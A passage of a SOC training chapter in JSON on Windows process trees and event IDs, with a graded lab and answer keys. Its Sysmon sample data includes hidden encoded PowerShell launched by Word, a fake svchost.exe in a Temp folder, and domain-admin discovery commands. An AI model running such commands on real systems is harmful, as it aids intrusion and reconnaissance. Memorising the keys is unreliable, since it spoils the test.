@@ -1,0 +1,1670 @@
+{
+ "id": "V0-C03",
+ "volume": 0,
+ "n": 3,
+ "tier": "soc100",
+ "week": 2,
+ "title": "Windows in One Sitting",
+ "tenant": "Enterprise Shared Services Group",
+ "mentor": "Communications Coach (Collaborative Coach persona)",
+ "attack": [
+  "T1059",
+  "T1547.001",
+  "T1543.003"
+ ],
+ "source": "V0-C03-Windows-in-One-Sitting.md",
+ "read": [
+  {
+   "h": "Cold open",
+   "md": "`svchost.exe` is running on the workstation you're looking at. So are 14 other copies of it. One of them was started by `winword.exe`. If that sentence doesn't stop you cold yet, it will by the end of this chapter, because `svchost.exe` has exactly one legitimate parent, and Microsoft Word is not it."
+  },
+  {
+   "h": "Why this matters",
+   "md": "Windows is 70 to 90% of enterprise endpoint telemetry. You cannot triage what you cannot recognise as abnormal, and you cannot recognise abnormal without a compact model of normal. This chapter is that model: processes, parents, services, autoruns, and the dozen event IDs that carry most of the signal."
+  },
+  {
+   "h": "Concepts",
+   "md": "**Processes and ancestry.** Every process has a parent. Windows boots a known tree: `System` starts `smss.exe`; `smss.exe` starts `csrss.exe` and `wininit.exe`; `wininit.exe` starts `services.exe`, which starts the service hosts (`svchost.exe`). Separately, `winlogon.exe` starts `userinit.exe`, which leads to `explorer.exe`, and `explorer.exe` starts everything the user launches. Deviations from expected ancestry are among the cheapest, strongest signals in security:\n\n| Normal | Suspicious |\n|---|---|\n| `services.exe → svchost.exe` | anything else → `svchost.exe` |\n| `explorer.exe → chrome.exe` | `winword.exe → powershell.exe` |\n| `svchost.exe → taskhostw.exe` | `sqlservr.exe → cmd.exe` (web/db servers spawning shells) |\n\n**Services and scheduled tasks.** Services (`services.exe`, registry `HKLM\\SYSTEM\\CurrentControlSet\\Services`) and scheduled tasks are the two workhorse persistence mechanisms. New service installed at 2 a.m. (Event 7045 / 4697) is always worth a look.\n\n**Registry run keys.** `HKCU\\...\\Run`, `HKLM\\...\\Run`, plus Winlogon shell/userinit values: programs that start at logon. Malware lives here because it's reliable and quiet (Sysmon EID 13 catches the write).\n\n**The event IDs that matter.** Learn these before any others:\n\n| ID | Log | Meaning |\n|---|---|---|\n| 4624 / 4625 | Security | Logon success / failure (LogonType 2 console, 3 network, 10 RDP) |\n| 4688 | Security | Process creation (enable command line!) |\n| 4672 | Security | Special privileges assigned (admin logon) |\n| 4720 / 4728 | Security | User created / added to privileged group |\n| 4697 / 7045 | Security / System | Service installed |\n| 1102 | Security | **Audit log cleared**, nearly always hostile |\n| Sysmon 1 | Sysmon | Process create with hashes, command line, parent |\n| Sysmon 3 | Sysmon | Network connection by process |\n| Sysmon 11 / 13 | Sysmon | File create / registry set |\n| Sysmon 22 | Sysmon | DNS query by process |\n\n**LOLBins in one paragraph.** Attackers prefer Microsoft's own binaries: `powershell.exe`, `cmd.exe`, `wscript.exe`, `mshta.exe`, `rundll32.exe`, `regsvr32.exe`, `certutil.exe`, `bitsadmin.exe`. Presence is not guilt: context (parent, command line, timing, rarity) is everything. That judgement is SOC 101's job; recognition is this chapter's."
+  },
+  {
+   "h": "Worked example",
+   "md": "Building a process tree from Sysmon EID 1 records (fields: UtcTime, Image, PID, ParentImage, ParentPID, CommandLine):\n\n```\n02:11:32 explorer.exe (3188)\n02:11:47 └─ winword.exe (4180) \"Q3-Reconciliation.docm\"\n02:12:03 └─ powershell.exe (6612) -nop -w hidden -enc SQBFAF...\n02:12:08 └─ powershell.exe (7040) (spawned copy, network out 443)\n```\n\nMethod: pick the interesting PID, walk ParentPID upward to the root, then walk downward collecting children. The tree *is* the story: user opened a macro document, the document ran hidden encoded PowerShell, PowerShell went to the network. You'll formalise this in V1; here you just need to be able to build the tree."
+  },
+  {
+   "h": "Common failure modes",
+   "md": "1. Judging a process by its name instead of its parent, path, and command line (attackers name things `svchost.exe` on purpose: the path `C:\\Users\\...\\svchost.exe` is the tell).\n2. Ignoring 4688 events with no command line: that's a logging-policy gap to report, not a dead end to shrug at.\n3. Memorising 60 event IDs badly instead of 12 well.\n4. Forgetting that absence of Sysmon events may mean the agent is dead, which is itself a finding (and a technique: T1562)."
+  },
+  {
+   "h": "Detection corner",
+   "md": "A detection team would keep rules like these: `office_spawns_encoded_powershell.yml` (you will meet it in full in T6.1), `new_service_unsigned_binary.yml` and `security_log_cleared_1102.yml`. You can now read all three."
+  },
+  {
+   "h": "Recap",
+   "md": "- Windows normal is a small, learnable tree; abnormal is deviation from it.\n- These event IDs carry most of the triage signal: know them cold.\n- Persistence lives in services, tasks, and run keys.\n- Name means nothing; parent, path, command line, and rarity mean everything.\n\n*Next: Linux in one sitting.*"
+  }
+ ],
+ "task": {
+  "title": "Build the process tree around PID 6612 and judge the odd parents",
+  "obj": "The tree around PID 6612 is built up and down, every parent that breaks the ancestry table is found, and two flagged processes are judged on parent, path and command line.",
+  "owner": "L2 Analyst",
+  "hrs": 1.25,
+  "skill": "Building a Windows process tree from Sysmon process-creation events and judging parent and child pairs in context.",
+  "card": {
+   "do": "You get eighteen process-creation events from one Enterprise Shared Services Group workstation. You will walk the tree around PID 6612 in both directions, tick every process whose parent breaks the ancestry table, and judge two of the flagged processes on their context.",
+   "read": "Concepts (processes and ancestry, the ancestry table, LOLBins), the Worked example and Common failure modes. In the lab: the note on how to read the extract and the Sysmon EID 1 table.",
+   "deliver": "An annotated process tree: the lineage, the odd parents and a judgement on two of them."
+  },
+  "subs": [
+   {
+    "code": "PROC-TREE",
+    "name": "Annotated process tree",
+    "fmt": "Platform (automatic)"
+   }
+  ],
+  "krs": [
+   {
+    "t": "The tree around PID 6612 is built, upward and downward",
+    "steps": [
+     1,
+     2,
+     3
+    ]
+   },
+   {
+    "t": "Every parent that breaks the ancestry table is found",
+    "steps": [
+     4
+    ]
+   },
+   {
+    "t": "Two flagged processes are judged on context, not on name",
+    "steps": [
+     5,
+     6
+    ]
+   }
+  ],
+  "msg": {
+   "at": 5,
+   "role": "Client Service Desk",
+   "text": "Hello, service desk at Enterprise Shared Services here. The user needs the laptop back for a deadline. We looked at the processes you flagged: powershell.exe and svchost.exe are both Microsoft programs and we see them on every machine. Will you mark those as normal Windows activity so we can return the laptop this morning?",
+   "opt": [
+    "Yes for those two names. Both are standard Windows programs, so I will mark them normal and keep only the rest open.",
+    "Not on the name alone. I am checking each one's parent, path and command line, and will tell you which are fine.",
+    "No. Word started PowerShell on that laptop, so every flagged process is hostile. Keep it off the network until told."
+   ],
+   "ans": 1,
+   "why": "The chapter says name means nothing; parent, path, command line and rarity mean everything. For Microsoft's own binaries it adds that presence is not guilt, so each process is judged on its context, neither cleared nor condemned by its name.",
+   "reasons": [
+    "The laptop goes back with processes cleared by their names. Attackers use Microsoft's binaries and copy their names on purpose, so this is the first failure mode in the chapter.",
+    "The desk gets an honest answer and a per-process result. You judge each one on parent, path and command line, which is what the chapter says settles it.",
+    "You condemn everything on one pair. The chapter says presence is not guilt, so a process with an innocent context is called hostile and the client stops trusting your calls."
+   ],
+   "ref": "Common failure modes"
+  },
+  "converted": true
+ },
+ "lab": {
+  "id": "V0-L3",
+  "title": "Lab 0.3: build a process tree and spot the odd parents",
+  "brief": "You get a process-creation extract from one workstation. You will build the tree around PID 6612, find every process whose parent breaks the ancestry table, and judge each one.",
+  "dataset": "Written for the platform, modelled on EVTX-ATTACK-SAMPLES Execution/ (18 Sysmon EID 1 events from the roughly 200 in the original file)",
+  "artifact": "An annotated process tree",
+  "rubric": [
+   [
+    "Tree correct",
+    44
+   ],
+   [
+    "Violations complete",
+    36
+   ],
+   [
+    "Reasoning",
+    20
+   ]
+  ],
+  "steps": [
+   {
+    "n": 1,
+    "kind": "fill",
+    "t": "Read the note and the extract, then link rows by PID and Parent PID to fill the four boxes.",
+    "pts": 4,
+    "data": [
+     {
+      "type": "text",
+      "title": "How to read the extract",
+      "md": "Each row is one process being created. **Parent PID** is the PID of another row; a parent that is not in the extract (such as 492 or 3120) started before it. The user on this workstation is m.fahad. m.fahad is a standard user with no admin rights: the account can write to its own profile under `C:\\Users\\m.fahad`, but not to `C:\\Program Files` or `C:\\Windows\\System32`. Use the ancestry table in the reading as your list of expected and suspicious pairs."
+     },
+     {
+      "type": "table",
+      "title": "Sysmon EID 1, ESSG-WS-0214, 02:00-02:20 UTC (18 of about 200 events)",
+      "h": [
+       "UtcTime",
+       "PID",
+       "Image",
+       "Parent PID",
+       "CommandLine"
+      ],
+      "r": [
+       [
+        "02:00:06",
+        "640",
+        "C:\\Windows\\System32\\services.exe",
+        "492",
+        "services.exe"
+       ],
+       [
+        "02:00:09",
+        "912",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k DcomLaunch -p"
+       ],
+       [
+        "02:00:10",
+        "1044",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k netsvcs -p"
+       ],
+       [
+        "02:00:31",
+        "2760",
+        "C:\\Windows\\System32\\taskhostw.exe",
+        "1044",
+        "taskhostw.exe"
+       ],
+       [
+        "02:00:48",
+        "5120",
+        "C:\\Windows\\System32\\spoolsv.exe",
+        "640",
+        "spoolsv.exe"
+       ],
+       [
+        "02:11:32",
+        "3188",
+        "C:\\Windows\\explorer.exe",
+        "3120",
+        "C:\\Windows\\Explorer.EXE"
+       ],
+       [
+        "02:11:39",
+        "3920",
+        "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+        "3188",
+        "\"chrome.exe\""
+       ],
+       [
+        "02:11:47",
+        "4180",
+        "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "3188",
+        "\"WINWORD.EXE\" \"Q3-Reconciliation.docm\""
+       ],
+       [
+        "02:12:03",
+        "6612",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "4180",
+        "powershell.exe -nop -w hidden -enc SQBFAF..."
+       ],
+       [
+        "02:12:08",
+        "7040",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "6612",
+        "powershell.exe -nop -w hidden -enc SQBFAF..."
+       ],
+       [
+        "02:12:41",
+        "7312",
+        "C:\\Users\\m.fahad\\AppData\\Local\\Temp\\svchost.exe",
+        "4180",
+        "svchost.exe"
+       ],
+       [
+        "02:13:20",
+        "7544",
+        "C:\\Windows\\System32\\whoami.exe",
+        "7040",
+        "whoami /all"
+       ],
+       [
+        "02:13:26",
+        "7580",
+        "C:\\Windows\\System32\\net.exe",
+        "7040",
+        "net group \"Domain Admins\" /domain"
+       ],
+       [
+        "02:14:02",
+        "7650",
+        "C:\\Windows\\System32\\cmd.exe",
+        "7312",
+        "cmd.exe /c dir C:\\Shares"
+       ],
+       [
+        "02:16:12",
+        "8964",
+        "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "3188",
+        "\"WINWORD.EXE\" /n \"C:\\Shared\\Templates\\Monthly-Report.dotm\""
+       ],
+       [
+        "02:16:30",
+        "9120",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "8964",
+        "powershell.exe -File \"C:\\Program Files\\EssgTemplates\\sync-templates.ps1\" -Quiet"
+       ],
+       [
+        "02:18:05",
+        "9288",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k UnistackSvcGroup"
+       ],
+       [
+        "02:19:40",
+        "9410",
+        "C:\\Windows\\System32\\notepad.exe",
+        "3188",
+        "notepad.exe"
+       ]
+      ]
+     }
+    ],
+    "o": "Done when: you have linked rows by PID and Parent PID and typed the four values.",
+    "help": {
+     "why": "Process events arrive as flat rows. Seeing which rows share a parent is the first move in turning them into a story.",
+     "h1": "Two columns link the rows to each other. Find them before you read the command lines.",
+     "h3": "To find a parent, go to the row and read its Parent PID. To find children, scan the Parent PID column for the number and count the rows that carry it. Count direct children only: a child's own child lists a different Parent PID. To find a program, read the end of the Image path."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Worked example",
+      "find": "the fields used to build a tree, and the method"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "what a parent missing from the extract means"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "the PID, Parent PID and Image columns"
+     }
+    ],
+    "fields": [
+     {
+      "label": "PID of the parent of PID 2760",
+      "ans": "1044",
+      "accept": [
+       "PID 1044",
+       "1044 (svchost.exe)",
+       "svchost.exe (1044)"
+      ]
+     },
+     {
+      "label": "Number of rows whose Parent PID is 640",
+      "ans": "4",
+      "accept": [
+       "four",
+       "4 rows",
+       "four rows"
+      ]
+     },
+     {
+      "label": "Number of rows whose Parent PID is 4180",
+      "ans": "2",
+      "accept": [
+       "two",
+       "2 rows",
+       "two rows"
+      ]
+     },
+     {
+      "label": "PID of the later of the two WINWORD.EXE rows",
+      "ans": "8964",
+      "accept": [
+       "PID 8964"
+      ]
+     }
+    ],
+    "why": "The row for 2760 lists Parent PID 1044; 640 is one link further up, the parent's own parent. Four rows list 640 as their parent: 912, 1044, 5120 and 9288. Counting 2760 as well gives five, but it is a grandchild and lists 1044. Two rows list 4180: 6612 and 7312; 7040 hangs below 6612, so it is not a direct child. Word runs twice, at 02:11:47 (4180) and 02:16:12 (8964), and the later one is 8964. The steps that follow lean on exactly these links.",
+    "how": {
+     "work": "At work, an L1 analyst does this when a process alert lands and the raw process-creation events come back as flat rows that must be linked before they mean anything.",
+     "job": "Link rows of the Sysmon table by PID and Parent PID to type four values.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will read the note and the eighteen rows, then answer four small questions that can only be answered by linking rows to each other.\nAt the end you can find any row's parent, and any parent's children, without hunting."
+      },
+      {
+       "k": "where",
+       "x": "`Read first`, above the answer form, lists every place this step's facts are: its evidence tabs and a section of the reading.\nOpened, it gives one line on what to look for in each place.\nEvery step has one, so look at it before you answer.",
+       "on": "readfirst"
+      },
+      {
+       "k": "where",
+       "x": "In the Sysmon table, `PID` is the row's own number and `Parent PID` is the number of the row that started it.\n`Image` is the full path of the program, and its last part is the program's name.",
+       "on": "data:1"
+      },
+      {
+       "k": "where",
+       "x": "The note under `How to read the extract` says what it means when a Parent PID matches no row.\nIt also describes the user whose workstation this is.",
+       "on": "data:0"
+      },
+      {
+       "k": "example",
+       "x": "Invented rows: PID 310 lists Parent PID 150 and runs notepad.exe. The row with PID 150 runs launcher.exe and started at 09:00:05.\nA box asks which program started 310: find the row whose PID is 150 and read its program, launcher.exe.\nAnother asks when that program started: the same row's time, 09:00:05."
+      },
+      {
+       "k": "you",
+       "x": "Take the first box: find the row, read its Parent PID and type that number.\nFor the counting boxes, run your eye down the Parent PID column only and count the matches.\nFor the last box, find the program in the Image column and take the PID of the later row."
+      },
+      {
+       "k": "check",
+       "x": "Each box is checked on its own and is worth a quarter of the step. A bare number is enough. Your first answer is final on every step of this task, so count twice before you type."
+      }
+     ],
+     "try": {
+      "kind": "fill",
+      "q": "Practise on another workstation. Link rows by PID and Parent PID to fill two boxes.",
+      "data": {
+       "type": "log",
+       "title": "Sysmon EID 1, ESSG-WS-0302 (5 rows)",
+       "lines": [
+        "PID 1830 mmc.exe parent 1660",
+        "PID 1902 eventvwr.exe parent 1830",
+        "PID 1957 perfmon.exe parent 1830",
+        "PID 2044 compmgmt.exe parent 1830",
+        "PID 2098 msinfo32.exe parent 1957"
+       ]
+      },
+      "fields": [
+       {
+        "label": "PID of the parent of PID 2098",
+        "key": "1957",
+        "also": [
+         "PID 1957",
+         "perfmon.exe (1957)"
+        ]
+       },
+       {
+        "label": "Number of children of PID 1830",
+        "key": "3",
+        "also": [
+         "three",
+         "3 rows",
+         "3 children"
+        ]
+       }
+      ],
+      "yes": "The row for PID 2098 lists parent 1957. Three rows list 1830 as their parent: 1902, 1957 and 2044. The row for 2098 lists 1957 instead.",
+      "no": "Find the row, then read its parent number. For the count, look down the parent column only."
+     }
+    }
+   },
+   {
+    "n": 2,
+    "kind": "fill",
+    "t": "Walk up from PID 6612 to the last parent the extract shows, then look one link down, and type what the tree gives you.",
+    "pts": 20,
+    "data": [
+     {
+      "type": "text",
+      "title": "How to read the extract",
+      "md": "Each row is one process being created. **Parent PID** is the PID of another row; a parent that is not in the extract (such as 492 or 3120) started before it. The user on this workstation is m.fahad. m.fahad is a standard user with no admin rights: the account can write to its own profile under `C:\\Users\\m.fahad`, but not to `C:\\Program Files` or `C:\\Windows\\System32`. Use the ancestry table in the reading as your list of expected and suspicious pairs."
+     },
+     {
+      "type": "table",
+      "title": "Sysmon EID 1, ESSG-WS-0214, 02:00-02:20 UTC (18 of about 200 events)",
+      "h": [
+       "UtcTime",
+       "PID",
+       "Image",
+       "Parent PID",
+       "CommandLine"
+      ],
+      "r": [
+       [
+        "02:00:06",
+        "640",
+        "C:\\Windows\\System32\\services.exe",
+        "492",
+        "services.exe"
+       ],
+       [
+        "02:00:09",
+        "912",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k DcomLaunch -p"
+       ],
+       [
+        "02:00:10",
+        "1044",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k netsvcs -p"
+       ],
+       [
+        "02:00:31",
+        "2760",
+        "C:\\Windows\\System32\\taskhostw.exe",
+        "1044",
+        "taskhostw.exe"
+       ],
+       [
+        "02:00:48",
+        "5120",
+        "C:\\Windows\\System32\\spoolsv.exe",
+        "640",
+        "spoolsv.exe"
+       ],
+       [
+        "02:11:32",
+        "3188",
+        "C:\\Windows\\explorer.exe",
+        "3120",
+        "C:\\Windows\\Explorer.EXE"
+       ],
+       [
+        "02:11:39",
+        "3920",
+        "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+        "3188",
+        "\"chrome.exe\""
+       ],
+       [
+        "02:11:47",
+        "4180",
+        "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "3188",
+        "\"WINWORD.EXE\" \"Q3-Reconciliation.docm\""
+       ],
+       [
+        "02:12:03",
+        "6612",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "4180",
+        "powershell.exe -nop -w hidden -enc SQBFAF..."
+       ],
+       [
+        "02:12:08",
+        "7040",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "6612",
+        "powershell.exe -nop -w hidden -enc SQBFAF..."
+       ],
+       [
+        "02:12:41",
+        "7312",
+        "C:\\Users\\m.fahad\\AppData\\Local\\Temp\\svchost.exe",
+        "4180",
+        "svchost.exe"
+       ],
+       [
+        "02:13:20",
+        "7544",
+        "C:\\Windows\\System32\\whoami.exe",
+        "7040",
+        "whoami /all"
+       ],
+       [
+        "02:13:26",
+        "7580",
+        "C:\\Windows\\System32\\net.exe",
+        "7040",
+        "net group \"Domain Admins\" /domain"
+       ],
+       [
+        "02:14:02",
+        "7650",
+        "C:\\Windows\\System32\\cmd.exe",
+        "7312",
+        "cmd.exe /c dir C:\\Shares"
+       ],
+       [
+        "02:16:12",
+        "8964",
+        "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "3188",
+        "\"WINWORD.EXE\" /n \"C:\\Shared\\Templates\\Monthly-Report.dotm\""
+       ],
+       [
+        "02:16:30",
+        "9120",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "8964",
+        "powershell.exe -File \"C:\\Program Files\\EssgTemplates\\sync-templates.ps1\" -Quiet"
+       ],
+       [
+        "02:18:05",
+        "9288",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k UnistackSvcGroup"
+       ],
+       [
+        "02:19:40",
+        "9410",
+        "C:\\Windows\\System32\\notepad.exe",
+        "3188",
+        "notepad.exe"
+       ]
+      ]
+     }
+    ],
+    "fields": [
+     {
+      "label": "Name of the oldest ancestor shown in this extract",
+      "ans": "explorer.exe",
+      "accept": [
+       "explorer",
+       "3188",
+       "C:\\Windows\\explorer.exe",
+       "explorer.exe (3188)",
+       "explorer (3188)",
+       "3188 explorer.exe",
+       "explorer.exe 3188",
+       "explorer.exe (PID 3188)",
+       "PID 3188",
+       "C:\\Windows\\Explorer.EXE (3188)"
+      ]
+     },
+     {
+      "label": "PID of the parent of PID 6612",
+      "ans": "4180",
+      "accept": [
+       "PID 4180",
+       "4180 (winword.exe)",
+       "winword.exe (4180)",
+       "4180 winword.exe"
+      ]
+     },
+     {
+      "label": "Time PID 7040 started (HH:MM:SS)",
+      "ans": "02:12:08",
+      "accept": [
+       "02:12:08 UTC",
+       "02:12:08Z",
+       "2:12:08",
+       "02.12.08",
+       "021208"
+      ]
+     }
+    ],
+    "why": "6612 has parent 4180 (winword.exe). 4180 has parent 3188 (explorer.exe), whose own parent 3120 is not in the extract, so explorer.exe is the root you can see. Walking down, 7040 is the copy that PID 6612 started at 02:12:08.",
+    "o": "Done when: you have walked from PID 6612 up to the last parent the extract shows, and down to its child, and typed the three values.",
+    "help": {
+     "why": "An alert names one process. Its ancestors say how it came to run, and its children say what it did next.",
+     "h1": "Walk one link at a time. Stop going up when the next parent is not a row in the extract.",
+     "h3": "Find the row for PID 6612 and read its Parent PID. Find that row and read its Parent PID again. Repeat until the parent is not in the extract; the last row you reached is the top. Then go back to PID 6612, find the rows that list it as their parent, and read the time from the row you need."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Worked example",
+      "find": "the method: walk upward to the root, then downward"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "how to treat a parent that is not in the extract"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "the Parent PID column, then the UtcTime of the child row"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this when an alert names one process and the first question is how it came to run and what it started next.",
+     "job": "Walk up from PID 6612 to the last parent the extract shows, then one link down, and type three values.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will walk the parent links upward from PID 6612 until the extract runs out, then look one link downward.\nAt the end you have the top of the visible tree, the direct parent and the start time of one child."
+      },
+      {
+       "k": "where",
+       "x": "In the Sysmon table, use `PID` and `Parent PID` to move between rows.\nUse `Image` for a program's name and `UtcTime` for when a row started.",
+       "on": "data:1"
+      },
+      {
+       "k": "where",
+       "x": "The note under `How to read the extract` says what it means when a Parent PID matches no row.\nThat is how you know the walk has reached the top.",
+       "on": "data:0"
+      },
+      {
+       "k": "example",
+       "x": "Invented rows: PID 2410 lists Parent PID 1766, PID 1766 lists 905, and PID 905 lists 611. No row has PID 611.\nA box asks how many links lie between 2410 and the last row you can reach.\nCount each jump: 2410 to 1766 is one, 1766 to 905 is two."
+      },
+      {
+       "k": "you",
+       "x": "Find the row for PID 6612 and note its Parent PID on paper.\nJump to that row and repeat until the Parent PID matches no row.\nAnswer each box from the row its label names, and type times as the table prints them."
+      }
+     ],
+     "try": {
+      "kind": "fill",
+      "q": "Practise on another workstation. Walk up from PID 2301 and type two values.",
+      "data": {
+       "type": "log",
+       "title": "Sysmon EID 1, ESSG-WS-0411 (5 rows)",
+       "lines": [
+        "PID 2050 code.exe parent 880",
+        "PID 2120 slack.exe parent 880",
+        "PID 2188 git.exe parent 2050",
+        "PID 2230 renderer.exe parent 2120",
+        "PID 2301 node.exe parent 2230"
+       ]
+      },
+      "fields": [
+       {
+        "label": "Name of the oldest ancestor shown for PID 2301",
+        "key": "slack.exe",
+        "also": [
+         "slack",
+         "2120",
+         "slack.exe (2120)"
+        ]
+       },
+       {
+        "label": "PID of the parent of PID 2230",
+        "key": "2120",
+        "also": [
+         "PID 2120",
+         "slack.exe (2120)"
+        ]
+       }
+      ],
+      "yes": "Walking up from 2301: its parent is 2230, whose parent is 2120, whose parent 880 is not a row. So slack.exe is the oldest ancestor shown, and code.exe sits on a different branch.",
+      "no": "Start at the row for PID 2301, read its Parent PID, jump to that row and repeat until the Parent PID matches no row. The last program reached is the answer to the first box."
+     }
+    }
+   },
+   {
+    "n": 3,
+    "kind": "multi",
+    "t": "Tick every process that sits on the lineage of PID 6612: its ancestors, itself and everything below it.",
+    "pts": 20,
+    "data": [
+     {
+      "type": "text",
+      "title": "How to read the extract",
+      "md": "Each row is one process being created. **Parent PID** is the PID of another row; a parent that is not in the extract (such as 492 or 3120) started before it. The user on this workstation is m.fahad. m.fahad is a standard user with no admin rights: the account can write to its own profile under `C:\\Users\\m.fahad`, but not to `C:\\Program Files` or `C:\\Windows\\System32`. Use the ancestry table in the reading as your list of expected and suspicious pairs."
+     },
+     {
+      "type": "table",
+      "title": "Sysmon EID 1, ESSG-WS-0214, 02:00-02:20 UTC (18 of about 200 events)",
+      "h": [
+       "UtcTime",
+       "PID",
+       "Image",
+       "Parent PID",
+       "CommandLine"
+      ],
+      "r": [
+       [
+        "02:00:06",
+        "640",
+        "C:\\Windows\\System32\\services.exe",
+        "492",
+        "services.exe"
+       ],
+       [
+        "02:00:09",
+        "912",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k DcomLaunch -p"
+       ],
+       [
+        "02:00:10",
+        "1044",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k netsvcs -p"
+       ],
+       [
+        "02:00:31",
+        "2760",
+        "C:\\Windows\\System32\\taskhostw.exe",
+        "1044",
+        "taskhostw.exe"
+       ],
+       [
+        "02:00:48",
+        "5120",
+        "C:\\Windows\\System32\\spoolsv.exe",
+        "640",
+        "spoolsv.exe"
+       ],
+       [
+        "02:11:32",
+        "3188",
+        "C:\\Windows\\explorer.exe",
+        "3120",
+        "C:\\Windows\\Explorer.EXE"
+       ],
+       [
+        "02:11:39",
+        "3920",
+        "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+        "3188",
+        "\"chrome.exe\""
+       ],
+       [
+        "02:11:47",
+        "4180",
+        "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "3188",
+        "\"WINWORD.EXE\" \"Q3-Reconciliation.docm\""
+       ],
+       [
+        "02:12:03",
+        "6612",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "4180",
+        "powershell.exe -nop -w hidden -enc SQBFAF..."
+       ],
+       [
+        "02:12:08",
+        "7040",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "6612",
+        "powershell.exe -nop -w hidden -enc SQBFAF..."
+       ],
+       [
+        "02:12:41",
+        "7312",
+        "C:\\Users\\m.fahad\\AppData\\Local\\Temp\\svchost.exe",
+        "4180",
+        "svchost.exe"
+       ],
+       [
+        "02:13:20",
+        "7544",
+        "C:\\Windows\\System32\\whoami.exe",
+        "7040",
+        "whoami /all"
+       ],
+       [
+        "02:13:26",
+        "7580",
+        "C:\\Windows\\System32\\net.exe",
+        "7040",
+        "net group \"Domain Admins\" /domain"
+       ],
+       [
+        "02:14:02",
+        "7650",
+        "C:\\Windows\\System32\\cmd.exe",
+        "7312",
+        "cmd.exe /c dir C:\\Shares"
+       ],
+       [
+        "02:16:12",
+        "8964",
+        "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "3188",
+        "\"WINWORD.EXE\" /n \"C:\\Shared\\Templates\\Monthly-Report.dotm\""
+       ],
+       [
+        "02:16:30",
+        "9120",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "8964",
+        "powershell.exe -File \"C:\\Program Files\\EssgTemplates\\sync-templates.ps1\" -Quiet"
+       ],
+       [
+        "02:18:05",
+        "9288",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k UnistackSvcGroup"
+       ],
+       [
+        "02:19:40",
+        "9410",
+        "C:\\Windows\\System32\\notepad.exe",
+        "3188",
+        "notepad.exe"
+       ]
+      ]
+     }
+    ],
+    "opt": [
+     "explorer.exe (3188)",
+     "chrome.exe (3920)",
+     "winword.exe (4180)",
+     "powershell.exe (6612)",
+     "powershell.exe (7040)",
+     "svchost.exe (7312)",
+     "whoami.exe (7544)",
+     "net.exe (7580)"
+    ],
+    "ans": [
+     0,
+     2,
+     3,
+     4,
+     6,
+     7
+    ],
+    "why": "Up from 6612 you collect winword.exe and explorer.exe; down you collect 7040 and its two children, whoami.exe and net.exe (PID 7040 is their parent). chrome.exe and the svchost.exe at 7312 hang off other parents, so they are on different branches.",
+    "o": "Done when: you have ticked the ancestors of PID 6612, the process itself and everything that descends from it, and nothing from another branch.",
+    "help": {
+     "why": "Scope depends on the lineage. A process on another branch belongs to another story, even if it started in the same minute.",
+     "h1": "Starting close in time does not put a process on the lineage. Only parent links do.",
+     "h3": "Use your walk from the last step for the ancestors. For descendants, find every row whose Parent PID is 6612, then every row whose Parent PID is one of those, and keep going until no new rows appear. For each option, check its Parent PID against the set you have built."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Worked example",
+      "find": "the tree drawn from the sample records"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "the Parent PID of each option's row"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this when scoping a process alert: only the processes on the alerted process's own line belong to its story, whatever else started nearby.",
+     "job": "Tick every process on the lineage of PID 6612: the ones above it, itself and everything below it.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will mark which of the eight listed processes are on the lineage of PID 6612: those above it, the process itself and everything that descends from it.\nAt the end you have the scope of this one story."
+      },
+      {
+       "k": "where",
+       "x": "In the Sysmon table, the number in brackets after each option is its PID.\nRead that row's `Parent PID` and ask whether the chain of parents leads to PID 6612, or from it.",
+       "on": "data:1"
+      },
+      {
+       "k": "example",
+       "x": "Invented: two copies of notepad.exe run, with PIDs 120 and 480. The lineage of 480 holds 480's own parent and children.\nThe other copy, 120, has the same program name but a different parent, so it is not on that lineage.\nA shared name does not join two lineages. Only Parent PID links do."
+      },
+      {
+       "k": "you",
